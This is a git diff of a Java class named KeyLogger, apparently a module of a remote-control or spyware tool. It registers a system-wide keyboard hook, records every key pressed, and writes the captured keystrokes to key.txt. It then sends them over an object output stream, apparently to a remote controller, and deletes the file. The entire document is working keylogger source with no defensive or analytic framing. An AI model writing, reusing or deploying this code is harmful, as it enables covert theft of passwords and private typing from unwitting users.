@@ -20,30 +20,39 @@ import org.jnativehook.keyboard.NativeKeyListener;
 
 
 public class KeyLogger implements NativeKeyListener {
-	public String record = "";
-	public ObjectOutputStream oos;
-	public String content="";
+	public volatile static String record="";
+	//public volatile static int count = 0;
+	public volatile static boolean flag;
+	public static ObjectOutputStream oos;
+	public static String content="";
 	public String key="";
-	public KeyLogger(ObjectOutputStream oos,String record) {
+	public File myObj;
+	public KeyLogger(ObjectOutputStream oos) {
 		// TODO Auto-generated constructor stub
 		this.oos = oos;
-		this.record = record;
+		//this.record = record;
 	}
 
-	public void nativeKeyPressed( NativeKeyEvent e) {
+	public  void nativeKeyPressed( NativeKeyEvent e) {
+		//if(flag==false) {
+		//myObj.delete();
+		//System.out.println(count);
+		//count++;
+		//System.out.println("Pressed");
+		//if(NativeKeyEvent.getKeyText(e.getKeyCode()) != "null") {
 		record+=" "+NativeKeyEvent.getKeyText(e.getKeyCode());
-		File myObj = new File("D:\\key.txt");
-		FileWriter fileWriter = null;
-		try {
-			fileWriter = new FileWriter("D:\\key.txt");
-		} catch (IOException e1) {
-			// TODO Auto-generated catch block
-			e1.printStackTrace();
-		}
-	    PrintWriter printWriter  = new PrintWriter(fileWriter);
-	    printWriter.print(record);           
-	    printWriter.close();
-}
+		//}
+		if (e.getKeyCode() == NativeKeyEvent.VC_ESCAPE) {
+            		try {
+                		GlobalScreen.unregisterNativeHook();
+              		  
+            		} catch (NativeHookException nativeHookException) {
+                		nativeHookException.printStackTrace();
+            		}
+        	}
+		//record = " ";
+
+	}
 	
 
 
@@ -55,15 +64,28 @@ public class KeyLogger implements NativeKeyListener {
 		//System.out.println("Key Typed: " + e.getKeyText(e.getKeyCode()));
 	}
 
-	public void get_Keylogger(ObjectOutputStream oos) {
-		
+	public void get_Keylogger(ObjectOutputStream oos) throws IOException {
+		//System.out.println("thread added");
+		//System.out.println(count);
+		//count++;
+		 File file = new File("key.txt");
+		 
+		 FileWriter fileWriter;
+		 fileWriter = new FileWriter("key.txt");
+		 PrintWriter printWriter  = new PrintWriter(fileWriter);
+		 printWriter.print("k");           
+		 printWriter.close();
 		  LogManager.getLogManager().reset();
 		  Logger logger = Logger.getLogger(GlobalScreen.class.getPackage().getName());
 
 		  logger.setLevel(Level.OFF);
+		  
+		 
 
 		try {
+			
 			GlobalScreen.registerNativeHook();
+		
 		}
 		catch (NativeHookException ex) {
 			System.err.println("There was a problem registering the native hook.");
@@ -71,10 +93,26 @@ public class KeyLogger implements NativeKeyListener {
 
 			System.exit(1);
 		}
+	if(flag==false) {
+		GlobalScreen.addNativeKeyListener(new KeyLogger(oos));}
+		// myObj = new File("D:\\key.txt");
+		//System.out.println("to here added");
 
-		GlobalScreen.addNativeKeyListener(new KeyLogger(oos,record));
 	}
-	public void send_KeyLogger() throws IOException, NativeHookException {
+	
+	public void delete() throws NativeHookException {
+	//GlobalScreen.addNativeKeyListener(new KeyLogger(oos));
+
+	//GlobalScreen.unregisterNativeHook();
+	record = " ";
+	//flag= true;
+
+	}
+
+	public void send_Keylogger() throws IOException {
+		flag= true;
+	//	System.out.println(flag);
+
 		/*GlobalScreen.unregisterNativeHook();
 		System.out.println(record);
 		File myObj = new File("D:\\key.txt");
@@ -84,15 +122,60 @@ public class KeyLogger implements NativeKeyListener {
 		printWriter.close();
 		//Escape();*/
 		// printWriter.close();
-		GlobalScreen.unregisterNativeHook();
+		
+		//GlobalScreen.registerNativeHook();
+		  LogManager.getLogManager().reset();
+		  Logger logger = Logger.getLogger(GlobalScreen.class.getPackage().getName());
 
-		Path fileName = Path.of("D:\\key.txt");
-		content = Files.readString(fileName);
-	  	System.out.println(content);
-	  	File file= new File("D:\\key.txt");
-    	file.delete();
-    	content="";
-		oos.writeObject(content);
-	}
+		  logger.setLevel(Level.OFF);
+		//record = " ";
+
+		  myObj = new File("key.txt");
+			FileWriter fileWriter = null;
+			try {
+				fileWriter = new FileWriter("key.txt");
+			} catch (IOException e1) {
+				// TODO Auto-generated catch block
+				e1.printStackTrace();
+			}
+		    PrintWriter printWriter  = new PrintWriter(fileWriter);
+		    printWriter.print(record);           
+		    printWriter.close();
+		try {
+			GlobalScreen.unregisterNativeHook();
+		} catch (NativeHookException e) {
+			// TODO Auto-generated catch block
+			e.printStackTrace();
+		}
+		
+		//myObj = new File("D:\\key.txt");
+		Path fileName = Path.of("key.txt");
+		try {
+			content = Files.readString(fileName);
+		} catch (IOException e) {
+			// TODO Auto-generated catch block
+			e.printStackTrace();
+		}
+		//System.out.println(content.length());
+		
+	  	if(content.length() == 1 && record==" "  ) {
+	  		//File file= new File("D:\\key.txt");
+	  		//myObj.delete();
+	  		String err="No key recorded";
+			try {
+				oos.writeObject(err);
+			} catch (IOException e) {
+				// TODO Auto-generated catch block
+				e.printStackTrace();
+			}
+			
+	  	} else {
+	  //	File file= new File("key.txt");
+    	//file.delete();
+		oos.writeObject(content);}
 	
+	   File file= new File("key.txt");
+	    file.delete();
+
+	}
 }
